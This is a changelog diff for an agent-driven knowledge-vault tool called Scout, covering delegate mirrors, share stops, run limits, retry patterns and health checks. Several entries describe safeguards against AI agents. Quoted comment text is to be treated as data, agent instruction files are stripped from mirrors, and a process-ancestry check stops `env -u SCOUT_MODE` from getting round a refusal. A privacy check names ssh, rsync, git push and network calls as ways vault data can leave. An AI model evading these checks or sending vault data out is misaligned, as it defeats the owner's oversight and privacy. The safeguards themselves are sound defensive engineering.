+- **A wishlist log that leaves a card lands verbatim in its progress note** (`engine/scout/wishlist/log_move.py`). The new `scoutctl wishlist check-log-move --data-dir <vault> <paths>` holds the wishlist phase's *the item file is a card, not a log* rule at commit, and the phase's commit step (`phases/modes/wishlist.md`, Step 3e) runs it with the paths it will commit, at most 3 tries. For each card in `docs/wishlist/` changed since the last commit, every dated line it lost must be in `docs/wishlist/progress/<item file name>` as the commit will hold it: byte for byte, in the card's order. Dated lines are those under a log heading (`## 2026-01-05`, `## Progress — 2026-01-05`; not a `Status` heading or one that only mentions a date), an entry that starts with a date or a ticked sub-task with a date, and that entry's sub-bullets and continuation lines. New entries may sit above the moved log, lines the note already held count, and a path may be a directory, as `git-safe-commit.sh` takes. Exit 1 names the item and the first missing line, quoted, and says when the note has it differing only in trailing spaces, line ending or non-breaking spaces; exit 2 means it couldn't check.
+
+### Changed
+- **`scoutctl delegate status --json` prints a versioned status document for the app's Agent copies card**
+  (#550; `engine/scout/delegate_status.py`). Per delegate: whether it is linked and listed, its mirror
+  remote (GitHub `owner/name`, or a local path with home as `~`, and only to the owner at the keyboard), the
+  last sync and its result, why a sync was refused (its code and a fixed sentence, never the refusal's
+  message), whether the mirror is behind, deploy-key counts, what the last mirror held (files, withheld,
+  left out, lines removed, and the files left out as agent config, #693), and whether the state's signature
+  matched (`state_unverified`). Every field it reads from `.scout-state/delegate-mirrors.json` is
+  shape-checked, and a state it can't trust (or can't parse, however deeply nested) shows in the document
+  instead of failing it. It never holds the key file's path, fingerprints, commit ids or note names. It
+  replaces the old `--json` dump of the raw link state. The text form prints the remote the same way, and only
+  to the owner at the keyboard; a delegate link state nested too deeply to parse is now refused as
+  `state_unreadable` rather than raising. `tests/fixtures/contract/delegate-status.json` is its contract fixture
+  (`SCOUT_REGEN_CONTRACT=1`), byte-copied to the app and checked by `contract.yml`.
+- **A delegate link remembers what its last mirror held**, as counts only (`last_counts`), so the status can
+  show them without a scan; `delegate sync` and `delegate preview --json` also report `agent_config`, the
+  number of files left out as agent config.
+- **Changelog entries are per-PR fragment files, so merging one PR no longer makes every other open PR conflict** (`changelog.d/README.md`, `engine/scout/scripts/changelog.py`, `scripts/release.sh`). A PR adds `plugin/changelog.d/<branch-slug>.<section>.md` and/or `apps/macos/changelog.d/<branch-slug>.<section>.md` holding its entry's bullets, instead of editing `## [Unreleased]`. `scripts/release.sh prepare` writes them into the new `## [X.Y.Z]` section, grouped by heading, after any entries still under `[Unreleased]`, and deletes them in the release commit; release notes, `rc` and `finalize` are unchanged. The `contract` job runs `python -m scout.scripts.changelog check`: every fragment must parse (a known section, `- ` bullets, no headings) and, on pull requests and in the merge queue, a PR may not change a fragment main already has, and it may not change a `## [X.Y.Z]` section main already has, which is how a merge of main after a release used to file an entry under the release just cut. A PR into `release/vX.Y.Z` may edit `[X.Y.Z]` (and may not add a fragment, which would never reach X.Y.Z), and a `Changelog-Edit-Released: X.Y.Z <why>` commit trailer allows a deliberate fix to that version's section. `.github/scripts/version-bump-only.sh` counts deleted fragments as part of a release bump, so release PRs still skip the heavy suites.
+- **Vault scripts that read the knowledge base around `scoutctl kb` are split by risk** (#505). A script
+  stays a `privacy.script-raw-kb-read` warning, ranked high, when what it reads can leave the vault: it
+  mentions a way to send (chat, mail, a web or network call, `ssh`/`rsync`/`git push`, a notifier or the
+  broker, `gh`, a Claude session, a synced folder, `drafts/`, code it builds at run time), it uses a vault script that does, another
+  vault script or runner runs it (so what it prints may be piped on), or it is too long or can't be read. Any
+  other, a checker whose output stays in the vault, is now a separate low-risk warning,
+  `privacy.script-raw-kb-read.internal`, grouped the same way, so a mature vault's checkers become one
+  low-risk line the owner can review once.
+
+### Deprecated
+- **`scoutctl bootstrap install|upgrade|auto --skip-claude`** (spec §8.9; Phase 1, task 1.8; `engine/scout/cli.py`, `engine/scout/scripts/bootstrap.py`). Bootstrap never starts Claude, so the flag did nothing. It is now hidden, still accepted and ignored, and prints a note to stderr. `BootstrapConfig.skip_claude` and `config_from_vault(skip_claude=…)` are removed. Scout.app never passed the flag.
+
+### Documentation
+- **A demo vault of invented data for screenshots** (`../docs/demo/build-demo-vault.sh`). It builds the eval fixture vault with a "today" page in the shape a real run writes, the item notes behind it, and a source conflict recorded as a `[contradicted]` KB note plus a review-queue entry. The builder's absolute paths are rewritten to `/Users/alex`, and a unit test holds the overlay to the eval allowlist, so a real name or home directory can't reach a public screenshot.
+- **The README says what Scout actually marks.** Confidence markers apply to knowledge-base claims (no marker means 2+ sources; `speculative` is now listed). Action items keep their sources in a note, and a conflict between sources goes to the review queue. It no longer promises a confidence tag on every action item.
+
+## [0.18.17] - 2026-11-18
+
+### Added
+- **`kb unshare` stops a share in Agnes at once, and only `kb share` at your keyboard clears the stop** (Shared Areas S1b, keboola/agnes-the-ai-analyst#6090 §4 and §5.6, on Agnes's A8b API, #7450; `engine/scout/kb/share_stops.py`, `engine/scout/kb/share.py`, `engine/scout/repo_sync.py`, `engine/scout/cli.py`).
+  - **The stop.** On a linked vault, `scoutctl kb unshare <folder or note> [--with …]` calls `POST /api/v1/me/knowledge-repository/shares/stop` before it narrows `scout-config.yaml`, always with `write_back: false` (the vault edit is Scout's), so readers lose the share from their next read, before any sync. A stop names the share's glob, so a note added under a stopped folder later stays stopped. It stops everyone, or each person or group named, a person admitted only through a shared group included: that stop lives in Agnes, since the vault can't say it. Agnes stops only a share it lists, so unsharing a subfolder of a broader share still waits for the next sync, and says so. `--dry-run` asks Agnes nothing and says what it would stop. When Agnes doesn't confirm a stop (unreachable, an error, a refusal, or a linked vault whose token is missing, has loose permissions or can't be read), the vault change is kept, the command exits 4 and says why, and running it again retries the stop; an Agnes without the stop endpoint isn't a failure.
+  - **`kb shares`** reads `GET …/shares` and shows each share's open stops (who, since when), stops on shares the vault no longer lists, and the stops cleared in the last 30 days with when. A stop on someone the vault shares with again (a hand edit, say) is flagged with the `kb share … --with` that lifts it. It also compares what Agnes serves with what the vault grants, and names a share Agnes still serves to someone the vault no longer shares with, with the `kb unshare` that retries the stop. A run that can't read the link token (the run sandbox) gets the vault-only view instead of a crash. `--json` carries them under `stops` per share and `agnes`.
+  - **Clearing.** `scoutctl kb share` clears a stop on the share (or inside it) for the people it names, through `POST …/shares/clear-stop`, after the preview and the confirm. Before clearing a stop for everyone, it stops each person or group Agnes still lists there that you didn't name, so clearing never lets back in someone you unshared. It never clears a stop for anyone else, or one on a broader share. Scout refuses the clear (exit 2, nothing written or sent) in a scheduled run, an engine-launched or agent run, any reader but `owner`, a process whose ancestry is a live scheduled run of this vault (read from the process table, so `env -u SCOUT_MODE` doesn't get past it), a delegate checkout, and when the vault's link token isn't a personal access token (its JWT `typ` isn't `pat`); Agnes refuses anything but the owner's PAT as a bearer too, and audits it. The token is read from `~/.scout-secrets` for the request only, never put in an environment or printed. No sync, and no Agnes page, clears a stop.
+  - **An older Agnes.** While the A8b endpoints answer a bare 404, or the instance's sharing switch is off, or Agnes can't be reached, the vault change is kept and the stop takes effect at the next `scoutctl repo sync`, as before; each says which.
+  - **`repo sync` pulls first** when Agnes's status reports `pending_server_commits` above 0 (a stop written into `scout-config.yaml`, say), even if `ls-remote` showed nothing new. `kb share` and `kb unshare` say to sync first when Agnes has such commits.
+- **Every final release also carries the DMG as `Scout.dmg`** (`scripts/release.sh`). It's a plain copy of the DMG that was just signed, notarized and stapled, so nothing signs it again. `/releases/latest/download/Scout.dmg` therefore always serves the newest Mac app, and the website's and READMEs' Download for Mac links can start the download directly instead of opening the releases page. An rc doesn't get one, since it is never Latest. Sparkle's appcast keeps the versioned name. Releases published before this one have no `Scout.dmg`, so the links switch over once the next release is out.
+- **An agent's mirror tells it how to use Scout, and `scoutctl delegate init` sets it up** (#550 V3; `engine/scout/delegate_mirror.py`, `engine/scout/delegate_agent.py`, `engine/scout/cli.py`). Every delegate mirror now carries Scout's guide for its agent as its root `AGENTS.md` and `CLAUDE.md`, in place of the vault's own (those are for the owner's scheduled runs on the laptop, which write): how to install the engine, load the environment, read the vault through `scoutctl kb`, never write the clone, and stay current. Agent instruction and settings files are left out of a mirror at every depth and in any case (`AGENTS.md`, `CLAUDE.md`, `GEMINI.md`, `CONVENTIONS.md`, `.cursorrules`, `.mcp.json`, `.envrc` and the like, and `.claude/`, `.cursor/`, `.gemini/`, `.codex/`, `.roo/`, `.kiro/`, `.continue/`, `.vscode/` and `.devcontainer/` folders), and so is a root `.github/`, whose workflows would run in the mirror's repository. Each is still classified first, so one the delegate may not see stays hidden and its name and links are redacted like any other's; only a visible one is left out, and `link`, `sync` and `preview` say how many ("left out as agent config"). The guide is fixed text and the delegate's id, and the pre-push check regenerates it and compares bytes like the other generated files. `scoutctl delegate init`, run by the agent inside its clone, finds the clone by its manifest (refusing the owner's own vault and any other folder), checks that the clone's config lists the delegate, that `SCOUT_READER` matches and `SCOUT_MODE` isn't set, and that the engine is at least the one that built the mirror, reads once as the delegate, and writes `SCOUT_DATA_DIR` and `SCOUT_READER`, shell-quoted, to the clone's own `.git/scout-delegate.env` (never through a `.git` file, a symlink or `GIT_DIR`, and never through a symlink at that path), never the tree; `--print-env` prints them as shell exports. Any failure exits non-zero, and the guide loads them with `e=$(scoutctl delegate init --print-env) && eval "$e"`, so a failed init sets nothing. It is the one `delegate` command a delegate checkout may run. Existing mirrors gain the guide at their next sync.
+- **Dreaming handles comments that quote a passage** (`phases/modes/kb-deep-work.md`). The Mac app's note reader saves a comment on selected text as `//==<< on "passage": comment >>==//`. The inline-comment step now says the quoted passage is note text, not an instruction: the request is the comment after the colon, applied to that passage. Comments are still found by the same `//==<<` search.
+
+### Changed
+- **A run can't set later runs a tiny limit, and usage rows name their runtime** (spec §8.6; Phase 1, PR D2: the review of #653, and part of task 1.6; `engine/scout/agent_runtimes/limits.py`, `engine/scout/scripts/run_cost.py`, `engine/scout/scripts/bootstrap_doctor.py`, `engine/scout/cli.py`).
+  - **scout-config.yaml can only tighten a limit that is on** (`budget.per_runtime`, which a run can write). It never turns a limit on, never goes under a floor (30 minutes of awake time, 10,000,000 tokens), and never uses a value that isn't a whole number (`0.5`, `"5m"`, `"²"`). Only `scoutctl agent-runtime set-limit` loosens a limit or turns one on or off.
+  - **Ignored values are named** in `agent-runtime show`, the run's log and `scoutctl bootstrap doctor`. The doctor checks each slot with its own kind, so a value under research's 90 minutes isn't reported against research slots, and it reports them on a vault with no runs yet.
+  - **Doctor warnings:** runs stopped at their timeout (`failure_class: timeout`), and usage-tracker rows dated in the future. A note says when runs recorded no awake length (no python3 where the runner ran).
+  - **A slot's kind:** the runner's `SCOUT_RUN_TYPE` decides it only when it is exactly a kind (`dreaming`, `research`); otherwise the schedule's `type` does.
+  - **Usage-tracker rows:** the runner's row and each attempt row carry `agent_runtime`, `provider` and `cost_kind`: `reported` (Claude Code's own cost), `priced` (from usage rows) or `unpriced` (tokens only). `cost_source` keeps its meaning, and a row without these keys is Claude Code's.
+  - **The daily token ceiling counts real tokens.** The runner's row carries the run's tokens (`tokens`, `input_tokens`, `output_tokens`, `cache_read_tokens`, `cache_creation_tokens`), measured from the run's transcripts and its subagents', each message once. Before, the ceiling read token fields no row had and counted 0. Rows dated in the future are skipped, since they would never age out.
+
+### Fixed
+- **`kb share --with <person>` on a hand-written `scope: org` entry is refused** (`engine/scout/kb/share.py`). It used to leave the entry `org`, which admits nobody in Agnes, and say nothing; it now says to remove the entry with `kb unshare <target> --with org` or give it a list of people, and writes nothing.
+- **A delegate sync's "left out as agent config" note names the root's `.github/` apart** (`engine/scout/delegate_mirror.py`). Those files were always counted and listed, but under "files agents read as their instructions or settings"; the note now gives them their own count, as GitHub automation that would run in the mirror's repository.
+- **A run that starts while another Claude Code process is refreshing the sign-in is retried, not lost** (`templates/scripts/claude-with-retry.sh.tmpl`, `templates/scripts/run-outcome.sh.tmpl`, `engine/scout/health.py`, `engine/scout/agent_runtimes/claude_code.py`, `engine/scout/diagnostics.py`). Claude Code shares one login across its processes. When a scheduled run started while another one (an open session, the desktop app) was refreshing that login's token, the CLI exited 1 within seconds, saying it couldn't verify the sign-in "yet" because the token was "still being refreshed". The retry wrapper called that "not classified as transient" and gave up, and `run-outcome.sh` filed it `failure_class: unknown`. One vault lost two scheduled runs to it in one day (2026-11-17), 3 s each.
+  - `TRANSIENT_PATTERNS` gains the observed sentence (`^(Error: )?(Claude Code )?couldn.{1,3}t verify your sign-in with Anthropic yet`) and its cause clause on a line Claude Code opens (`^(Error: )?Claude Code .{0,80}sign-in token was still being refreshed`), in case the sentence is reworded. Both are anchored to the line start, as the CLI prints the sentence: the log tail also holds the session's own output, and a briefing that quotes the incident must not rerun the whole session. `.{1,3}` takes a straight or curly apostrophe in a byte-wise locale. Both say "yet" / "still": a real signed-out state words itself differently and stays unretried, on `AUTH_PATTERNS`.
+  - The retry keeps the existing backoff, 60 s by default. The refresh is one token request by the other process and is done in seconds. `SCOUT_RETRY_MAX` still bounds it, so a race that is still there on the last attempt ends the run.
+  - A run that fails on it is filed as the new `failure_class: auth_race`, judged on the last attempt, after `oauth_expired`: a retry that then hits a real sign-out is still `oauth_expired`, and a race the retry got past doesn't name the failure. `scoutctl health` quotes the CLI's line with the account's address written as `<email>` (every quoted failure line now drops addresses), and a recurring-failures finding led by `auth_race` says the login is fine. A streak made only of sign-in races keeps `runs.failing` yellow until it has cost three runs (`RECURRING_FAILURE_THRESHOLD`; other streaks turn red at two), and its fix says the sign-in was busy instead of sending you to `scoutctl bootstrap doctor`. `scoutctl diagnostics` keeps the value, and the run-ledger contract fixture carries an `auth_race` row.
+  - **Upgrading.** Both scripts reach a vault with `/scout-update`. Until then, a vault keeps failing these runs unretried.
+- **The run-limit doctor checks raise no false alarms, and quote a run-written value cut short** (follow-up to the review of #654; `engine/scout/agent_runtimes/limits.py`).
+  - The future-dated-row warning counts only the runner's rows, the only ones the daily token ceiling and its formula read. Another source's rows, in whatever clock it writes, can no longer raise it.
+  - A value `agent-runtime exec` and `scoutctl bootstrap doctor` report as ignored is quoted at most 60 characters long, so a huge value a run wrote into `scout-config.yaml` can't bloat the run log or the doctor.
 - **Each run gets its own log, even two runs in one minute** (`templates/run-scout.sh.tmpl`, `templates/run-dreaming.sh.tmpl`, `templates/run-research.sh.tmpl`, `engine/scout/health.py`, `templates/scripts/session-lane-liveness.py`). Run logs were named to the minute, so a second run in the same minute, usually one the session lock skipped, wrote its skip line into the running session's log, and the app showed the running session as skipped.
   - A runner now claims `<stem>-YYYY-MM-DD_HH-MM.log` atomically (noclobber, so an existing log is never truncated) and keeps that name when it is first in its minute, which is almost always. When another run already holds it, the runner logs to `<stem>-YYYY-MM-DD_HH-MM-SS-PID.log` instead.
   - The run ledger's `log` field, `scoutctl health` and `session-lane-liveness.py` read both names. The newest log is picked by start time, then PID, never by text order, in which `…_09-03-25-4242.log` sorts before `…_09-03.log`.
   - **Upgrading.** The runners and `scripts/session-lane-liveness.py` reach a vault with `/scout-update`. A vault edit far from the runners' log-name lines merges. An edit right next to them (the `SCOUTCTL_BIN` or `LOCK_FILE` line) parks the update for `scoutctl bootstrap drift`, and that runner keeps working with minute-named logs until it is merged.
+- **Run health no longer says "healthy" on a day a run failed** (`engine/scout/health.py`; UI audit R1). The failing streak (`runs.failing`) cleared on any later success, so a morning briefing that failed, followed by a consolidation that finished, read healthy all day. A new yellow finding, `runs.failed_today`, names each schedule that failed today (the vault's day, as the usage summary counts it) and hasn't finished a run since, with its newest failure's error line and log. A later success of that same schedule clears it; a skip doesn't. A run no schedule runs (a manual run, or a trigger's skill) clears on any later finished run. Schedules in the current failing streak are left to `runs.failing`, and while `runs.recurring` fires it names them instead ("Still failing today …"), so one problem is one warning. `scoutctl health`, the doctor and `scoutctl runs` all carry it.
+- **The doctor reports privacy drift once per kind, not once per file** (`engine/scout/scripts/bootstrap_doctor.py`, `engine/scout/scripts/bootstrap_auto.py`; part of #505). A mature vault got one warning per vault script that reads the knowledge base around `scoutctl kb`, 34 of the same paragraph. When several files break the same rule, the doctor now prints one warning with the count and the first two names, and `bootstrap doctor --json` adds `warning_groups` (`kind`, `summary`, `count`, `items`) so a client can list the files behind it; each group's `summary` is also in `warnings`. One file keeps its own message. `scoutctl bootstrap drift` still lists every file. Ranking scripts by what their output reaches, and marking one as reviewed, stay open in #505.
+
+- **The run ledger says when a connector-event trigger started a run** (`templates/scripts/run-outcome.sh.tmpl`, `engine/scout/health.py`). Such a run sets `SCOUT_FORCE_MODE` to its skill, so its ledger row read `trigger: "schedule"`, with the skill as its `slot`. The app's "Run again" took that as a schedule to re-run: `fire-now` then failed with "unknown slot", or fired a schedule that happened to share the skill's name. A run with `SCOUT_TRIGGER_ID` set now records `trigger: "event"`, and `scoutctl runs --json` passes it through. Vaults get the new `scripts/run-outcome.sh` with `/scout-update`; until then event runs still read as `schedule`.
+- **`/scout-status` KB Health sets aside more personal paperwork** (UI audit card R5; `commands/scout-status.md`). Under a `personal` folder, certificates, estimates, warranties and payslips are now set aside along with receipts and invoices. The "Not counted" line reads `A archived, P paperwork`. Outside `personal/` those words name work notes, so they stay live. Reports are never set aside. The app's KB Health uses the same rule.
 
 ## [0.18.16] - 2026-11-17
 
